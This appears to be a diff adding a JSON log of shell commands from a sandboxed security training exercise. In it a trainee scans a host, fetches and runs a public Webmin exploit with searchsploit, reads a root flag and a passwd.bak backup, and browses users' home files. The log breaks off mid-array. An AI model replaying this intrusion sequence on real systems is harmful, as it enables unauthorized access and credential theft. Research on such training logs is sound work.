@@ -1,0 +1,2405 @@
+{
+ "session_id": "svabensky-Locust_3302_2020-07-15_sandbox-56-0",
+ "user": "",
+ "src_ip": "",
+ "src_port": 0,
+ "started_epoch": 1594797664.9768,
+ "mode": "exec",
+ "commands": [
+  {
+   "index": 0,
+   "text": "nmap 172.18.1.15",
+   "t_start": 0.0,
+   "t_enter": 0.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 1,
+   "text": "nmap -Pn 172.18.1.15",
+   "t_start": 23.60842800140381,
+   "t_enter": 23.60842800140381,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 2,
+   "text": "nmap -Pn -p- 172.18.1.15",
+   "t_start": 111.33946299552917,
+   "t_enter": 111.33946299552917,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 3,
+   "text": "ls",
+   "t_start": 237.67429494857788,
+   "t_enter": 237.67429494857788,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 4,
+   "text": "nmap 172.18.1.5",
+   "t_start": 260.23668098449707,
+   "t_enter": 260.23668098449707,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 5,
+   "text": "nmap -sC 172.18.1.5",
+   "t_start": 303.3304259777069,
+   "t_enter": 303.3304259777069,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 6,
+   "text": "nmap -sV 172.18.1.5",
+   "t_start": 326.8177480697632,
+   "t_enter": 326.8177480697632,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 7,
+   "text": "nmap -sC -sV -p 10000 172.18.1.5",
+   "t_start": 359.4847791194916,
+   "t_enter": 359.4847791194916,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 8,
+   "text": "msfconsole",
+   "t_start": 538.1204221248627,
+   "t_enter": 538.1204221248627,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 9,
+   "text": "searchsploit webmin",
+   "t_start": 747.4895679950714,
+   "t_enter": 747.4895679950714,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 10,
+   "text": "searchsploit -m exploits/linux/remote/47230.rb",
+   "t_start": 783.1048021316528,
+   "t_enter": 783.1048021316528,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 11,
+   "text": "nano /usr/share/exploitdb/exploits/linux/remote/47230.rb",
+   "t_start": 798.6210870742798,
+   "t_enter": 798.6210870742798,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 12,
+   "text": "chmod +x /usr/share/exploitdb/exploits/linux/remote/47230.rb",
+   "t_start": 822.3226871490479,
+   "t_enter": 822.3226871490479,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 13,
+   "text": "cd /usr/share/exploitdb/exploits/linux/remote/",
+   "t_start": 835.4227919578552,
+   "t_enter": 835.4227919578552,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 14,
+   "text": "ls",
+   "t_start": 836.1684560775757,
+   "t_enter": 836.1684560775757,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 15,
+   "text": "./47230.rb",
+   "t_start": 858.5499939918518,
+   "t_enter": 858.5499939918518,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 16,
+   "text": "ruby 47230.rb",
+   "t_start": 1073.0163850784302,
+   "t_enter": 1073.0163850784302,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 17,
+   "text": "./47230.rb",
+   "t_start": 1142.0084750652313,
+   "t_enter": 1142.0084750652313,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 18,
+   "text": "nano 47230.rb",
+   "t_start": 1154.53165102005,
+   "t_enter": 1154.53165102005,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 19,
+   "text": "cat /root/flag",
+   "t_start": 1648.0696461200714,
+   "t_enter": 1648.0696461200714,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 20,
+   "text": "cd /root/ | ls -la",
+   "t_start": 1656.2342491149902,
+   "t_enter": 1656.2342491149902,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 21,
+   "text": "cat config",
+   "t_start": 1752.5288610458374,
+   "t_enter": 1752.5288610458374,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 22,
+   "text": "cat webmin.schema",
+   "t_start": 1761.2692921161652,
+   "t_enter": 1761.2692921161652,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 23,
+   "text": "cat help",
+   "t_start": 1859.1809301376343,
+   "t_enter": 1859.1809301376343,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 24,
+   "text": "ls",
+   "t_start": 1862.6490919589996,
+   "t_enter": 1862.6490919589996,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 25,
+   "text": "cat module.info.cz",
+   "t_start": 1885.1700649261475,
+   "t_enter": 1885.1700649261475,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 26,
+   "text": "cat schema.cgi",
+   "t_start": 1898.7409999370575,
+   "t_enter": 1898.7409999370575,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 27,
+   "text": "cat config",
+   "t_start": 2028.66627907753,
+   "t_enter": 2028.66627907753,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 28,
+   "text": "ls",
+   "t_start": 2041.1101551055908,
+   "t_enter": 2041.1101551055908,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 29,
+   "text": "cat webmin.schema",
+   "t_start": 2066.834165096283,
+   "t_enter": 2066.834165096283,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 30,
+   "text": "ls",
+   "t_start": 2084.9946200847626,
+   "t_enter": 2084.9946200847626,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 31,
+   "text": "cat schema.cgi",
+   "t_start": 2105.0708820819855,
+   "t_enter": 2105.0708820819855,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 32,
+   "text": "cat backup_config.pl",
+   "t_start": 2135.506420135498,
+   "t_enter": 2135.506420135498,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 33,
+   "text": "ls -la",
+   "t_start": 2149.5483269691467,
+   "t_enter": 2149.5483269691467,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 34,
+   "text": "cat config.info.hr",
+   "t_start": 2189.979140996933,
+   "t_enter": 2189.979140996933,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 35,
+   "text": "ls",
+   "t_start": 2206.8286080360413,
+   "t_enter": 2206.8286080360413,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 36,
+   "text": "find /root/*[0-9][0-9][0-9][0-0][0-9]",
+   "t_start": 2397.6847081184387,
+   "t_enter": 2397.6847081184387,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 37,
+   "text": "find /root/*[0-9][0-9][0-9][0-0][0-9]*",
+   "t_start": 2417.8359789848328,
+   "t_enter": 2417.8359789848328,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 38,
+   "text": "grep -rnw \"/root/\"",
+   "t_start": 2560.9492020606995,
+   "t_enter": 2560.9492020606995,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 39,
+   "text": "wget http://raw.githubusercontent.com/petrmarinec/awdawd/master/FILE",
+   "t_start": 2619.720945119858,
+   "t_enter": 2619.720945119858,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 40,
+   "text": "ls",
+   "t_start": 2621.5974731445312,
+   "t_enter": 2621.5974731445312,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 41,
+   "text": "cat FILE",
+   "t_start": 2627.543151140213,
+   "t_enter": 2627.543151140213,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 42,
+   "text": "grep -rnw \"/root/\" -e '[0-9]+([^0-9]+[0-9]+){4}'",
+   "t_start": 2695.5438990592957,
+   "t_enter": 2695.5438990592957,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 43,
+   "text": "ls",
+   "t_start": 2771.3830740451813,
+   "t_enter": 2771.3830740451813,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 44,
+   "text": "y",
+   "t_start": 2798.2483201026917,
+   "t_enter": 2798.2483201026917,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 45,
+   "text": "cd /root/",
+   "t_start": 2803.066395998001,
+   "t_enter": 2803.066395998001,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 46,
+   "text": "ls",
+   "t_start": 2804.3367359638214,
+   "t_enter": 2804.3367359638214,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 47,
+   "text": "cat WARNING-READ-ME.txt",
+   "t_start": 2815.983817100525,
+   "t_enter": 2815.983817100525,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 48,
+   "text": "ifconfig",
+   "t_start": 2872.8478059768677,
+   "t_enter": 2872.8478059768677,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 49,
+   "text": "nmap 172.18.1.5/24",
+   "t_start": 2900.4701499938965,
+   "t_enter": 2900.4701499938965,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 50,
+   "text": "nmap 172.18.1.5",
+   "t_start": 3144.1121599674225,
+   "t_enter": 3144.1121599674225,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 51,
+   "text": "ps aux",
+   "t_start": 3149.942822933197,
+   "t_enter": 3149.942822933197,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 52,
+   "text": "nmap 172.18.1.5/24",
+   "t_start": 3163.4067900180817,
+   "t_enter": 3163.4067900180817,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 53,
+   "text": "ifconfig",
+   "t_start": 3183.207710981369,
+   "t_enter": 3183.207710981369,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 54,
+   "text": "nmap 172.18.1.1",
+   "t_start": 3270.3343200683594,
+   "t_enter": 3270.3343200683594,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 55,
+   "text": "nmap 172.18.1.1/24",
+   "t_start": 3277.049334049225,
+   "t_enter": 3277.049334049225,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 56,
+   "text": "nmap 172.18.1.5",
+   "t_start": 3349.1157059669495,
+   "t_enter": 3349.1157059669495,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 57,
+   "text": "ls",
+   "t_start": 3572.26126909256,
+   "t_enter": 3572.26126909256,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 58,
+   "text": "cat WARNIN-READ-ME.txt",
+   "t_start": 3578.337338924408,
+   "t_enter": 3578.337338924408,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 59,
+   "text": "cat WARNING-READ-ME.txt",
+   "t_start": 3588.302675008774,
+   "t_enter": 3588.302675008774,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 60,
+   "text": "ls",
+   "t_start": 3612.4686629772186,
+   "t_enter": 3612.4686629772186,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 61,
+   "text": "cd /root/",
+   "t_start": 3679.4255390167236,
+   "t_enter": 3679.4255390167236,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 62,
+   "text": "ls",
+   "t_start": 3689.4380259513855,
+   "t_enter": 3689.4380259513855,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 63,
+   "text": "cat WARNING-READ-ME.txt",
+   "t_start": 3702.154932975769,
+   "t_enter": 3702.154932975769,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 64,
+   "text": "ls",
+   "t_start": 3732.3647940158844,
+   "t_enter": 3732.3647940158844,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 65,
+   "text": "ifconfig",
+   "t_start": 3739.6333949565887,
+   "t_enter": 3739.6333949565887,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 66,
+   "text": "nmap",
+   "t_start": 3989.6926889419556,
+   "t_enter": 3989.6926889419556,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 67,
+   "text": "fping -ag 172.18.1.5/24",
+   "t_start": 4025.3909859657288,
+   "t_enter": 4025.3909859657288,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 68,
+   "text": "apt get-install nmap",
+   "t_start": 4037.222986936569,
+   "t_enter": 4037.222986936569,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 69,
+   "text": "ls",
+   "t_start": 4116.54089307785,
+   "t_enter": 4116.54089307785,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 70,
+   "text": "cd /var",
+   "t_start": 4122.09295797348,
+   "t_enter": 4122.09295797348,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 71,
+   "text": "ls",
+   "t_start": 4123.280899047852,
+   "t_enter": 4123.280899047852,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 72,
+   "text": "cd webmin",
+   "t_start": 4131.696448087692,
+   "t_enter": 4131.696448087692,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 73,
+   "text": "ls",
+   "t_start": 4132.194828987122,
+   "t_enter": 4132.194828987122,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 74,
+   "text": "cat miniserv.log",
+   "t_start": 4139.798551082611,
+   "t_enter": 4139.798551082611,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 75,
+   "text": "clear",
+   "t_start": 4146.410587072372,
+   "t_enter": 4146.410587072372,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 76,
+   "text": "export TERM=xterm",
+   "t_start": 4156.684855937958,
+   "t_enter": 4156.684855937958,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 77,
+   "text": "clear",
+   "t_start": 4158.883535146713,
+   "t_enter": 4158.883535146713,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 78,
+   "text": "l",
+   "t_start": 4159.4880430698395,
+   "t_enter": 4159.4880430698395,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 79,
+   "text": "ls",
+   "t_start": 4166.9628801345825,
+   "t_enter": 4166.9628801345825,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 80,
+   "text": "cd ..",
+   "t_start": 4172.535444021225,
+   "t_enter": 4172.535444021225,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 81,
+   "text": "ls",
+   "t_start": 4174.228662014008,
+   "t_enter": 4174.228662014008,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 82,
+   "text": "cd backups",
+   "t_start": 4181.542458057404,
+   "t_enter": 4181.542458057404,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 83,
+   "text": "ls",
+   "t_start": 4182.228446960449,
+   "t_enter": 4182.228446960449,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 84,
+   "text": "cd /home",
+   "t_start": 4189.45359992981,
+   "t_enter": 4189.45359992981,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 85,
+   "text": "ls",
+   "t_start": 4189.945495128632,
+   "t_enter": 4189.945495128632,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 86,
+   "text": "cd alice",
+   "t_start": 4193.587108135223,
+   "t_enter": 4193.587108135223,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 87,
+   "text": "ls",
+   "t_start": 4194.192265987396,
+   "t_enter": 4194.192265987396,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 88,
+   "text": "ls -la",
+   "t_start": 4252.758590936661,
+   "t_enter": 4252.758590936661,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 89,
+   "text": "cat .bashrc",
+   "t_start": 4260.206057071686,
+   "t_enter": 4260.206057071686,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 90,
+   "text": "cd ..",
+   "t_start": 4275.605692148209,
+   "t_enter": 4275.605692148209,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 91,
+   "text": "ls",
+   "t_start": 4294.5077221393585,
+   "t_enter": 4294.5077221393585,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 92,
+   "text": "cd bob",
+   "t_start": 4297.184858083725,
+   "t_enter": 4297.184858083725,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 93,
+   "text": "ls",
+   "t_start": 4298.151826143265,
+   "t_enter": 4298.151826143265,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 94,
+   "text": "cd ..",
+   "t_start": 4301.945745944977,
+   "t_enter": 4301.945745944977,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 95,
+   "text": "cd debian",
+   "t_start": 4304.960768938065,
+   "t_enter": 4304.960768938065,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 96,
+   "text": "ls",
+   "t_start": 4306.512434959412,
+   "t_enter": 4306.512434959412,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 97,
+   "text": "cd ..",
+   "t_start": 4309.189425945282,
+   "t_enter": 4309.189425945282,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 98,
+   "text": "cd eve",
+   "t_start": 4311.387490987778,
+   "t_enter": 4311.387490987778,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 99,
+   "text": "ls",
+   "t_start": 4312.464072942734,
+   "t_enter": 4312.464072942734,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 100,
+   "text": "cd ..",
+   "t_start": 4319.08220410347,
+   "t_enter": 4319.08220410347,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 101,
+   "text": "cd bob",
+   "t_start": 4320.401962041855,
+   "t_enter": 4320.401962041855,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 102,
+   "text": "cd /var",
+   "t_start": 4384.549638032913,
+   "t_enter": 4384.549638032913,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 103,
+   "text": "ls",
+   "t_start": 4389.7039630413055,
+   "t_enter": 4389.7039630413055,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 104,
+   "text": "cd local",
+   "t_start": 4396.238029003143,
+   "t_enter": 4396.238029003143,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 105,
+   "text": "ls",
+   "t_start": 4397.061108112335,
+   "t_enter": 4397.061108112335,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 106,
+   "text": "cd ..",
+   "t_start": 4399.70042014122,
+   "t_enter": 4399.70042014122,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 107,
+   "text": "cd webmin",
+   "t_start": 4410.899892091751,
+   "t_enter": 4410.899892091751,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 108,
+   "text": "ls",
+   "t_start": 4411.412320137024,
+   "t_enter": 4411.412320137024,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 109,
+   "text": "ls",
+   "t_start": 4418.454044103622,
+   "t_enter": 4418.454044103622,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 110,
+   "text": "cat miniserv.log",
+   "t_start": 4463.685797929764,
+   "t_enter": 4463.685797929764,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 111,
+   "text": "ls",
+   "t_start": 4556.652445077896,
+   "t_enter": 4556.652445077896,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 112,
+   "text": "nmap",
+   "t_start": 4562.686002969742,
+   "t_enter": 4562.686002969742,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 113,
+   "text": "cd /home",
+   "t_start": 4564.404855012894,
+   "t_enter": 4564.404855012894,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 114,
+   "text": "ls",
+   "t_start": 4565.253804922104,
+   "t_enter": 4565.253804922104,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 115,
+   "text": "ls",
+   "t_start": 4567.492641925812,
+   "t_enter": 4567.492641925812,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 116,
+   "text": "cd ..",
+   "t_start": 4568.512238025665,
+   "t_enter": 4568.512238025665,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 117,
+   "text": "ls",
+   "t_start": 4569.010404109955,
+   "t_enter": 4569.010404109955,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 118,
+   "text": "cd backusp",
+   "t_start": 4572.834728002548,
+   "t_enter": 4572.834728002548,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 119,
+   "text": "ls",
+   "t_start": 4573.498399972916,
+   "t_enter": 4573.498399972916,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 120,
+   "text": "cd backups",
+   "t_start": 4576.035537958145,
+   "t_enter": 4576.035537958145,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 121,
+   "text": "ls",
+   "t_start": 4576.640687942505,
+   "t_enter": 4576.640687942505,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 122,
+   "text": "cat passwd.bak",
+   "t_start": 4585.175461053848,
+   "t_enter": 4585.175461053848,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 123,
+   "text": "clear",
+   "t_start": 4590.030971050262,
+   "t_enter": 4590.030971050262,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 124,
+   "text": "ls",
+   "t_start": 4591.467262983322,
+   "t_enter": 4591.467262983322,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 125,
+   "text": "cd ..",
+   "t_start": 4592.74521613121,
+   "t_enter": 4592.74521613121,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 126,
+   "text": "cd ..",
+   "t_start": 4593.806813955307,
+   "t_enter": 4593.806813955307,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 127,
+   "text": "ls",
+   "t_start": 4596.89097905159,
+   "t_enter": 4596.89097905159,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 128,
+   "text": "cd /home",
+   "t_start": 4790.565215110779,
+   "t_enter": 4790.565215110779,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 129,
+   "text": "ls",
+   "t_start": 4791.641420125961,
+   "t_enter": 4791.641420125961,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 130,
+   "text": "cd alice",
+   "t_start": 4794.179067134857,
+   "t_enter": 4794.179067134857,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 131,
+   "text": "ls",
+   "t_start": 4795.268496990204,
+   "t_enter": 4795.268496990204,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 132,
+   "text": "ls -la",
+   "t_start": 4799.003298997879,
+   "t_enter": 4799.003298997879,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 133,
+   "text": "cat .bash_logout",
+   "t_start": 4808.864968061447,
+   "t_enter": 4808.864968061447,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 134,
+   "text": "cd ..",
+   "t_start": 4813.060765981674,
+   "t_enter": 4813.060765981674,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 135,
+   "text": "ls",
+   "t_start": 4814.4310121536255,
+   "t_enter": 4814.4310121536255,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 136,
+   "text": "cd bob",
+   "t_start": 4816.541352033615,
+   "t_enter": 4816.541352033615,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 137,
+   "text": "ls",
+   "t_start": 4817.505252122879,
+   "t_enter": 4817.505252122879,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 138,
+   "text": "ls -la",
+   "t_start": 4820.485110044479,
+   "t_enter": 4820.485110044479,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 139,
+   "text": "cat .profile",
+   "t_start": 4827.113986968994,
+   "t_enter": 4827.113986968994,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 140,
+   "text": "cd ..",
+   "t_start": 4828.989593029022,
+   "t_enter": 4828.989593029022,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 141,
+   "text": "ls",
+   "t_start": 4829.554311037064,
+   "t_enter": 4829.554311037064,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 142,
+   "text": "cd debian",
+   "t_start": 4832.618623018265,
+   "t_enter": 4832.618623018265,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 143,
+   "text": "ls -la",
+   "t_start": 4834.763200044632,
+   "t_enter": 4834.763200044632,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 144,
+   "text": "cat .bashrc",
+   "t_start": 4843.045663118362,
+   "t_enter": 4843.045663118362,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 145,
+   "text": "ls",
+   "t_start": 4849.339792013168,
+   "t_enter": 4849.339792013168,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 146,
+   "text": "ls -la",
+   "t_start": 4852.0897381305695,
+   "t_enter": 4852.0897381305695,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
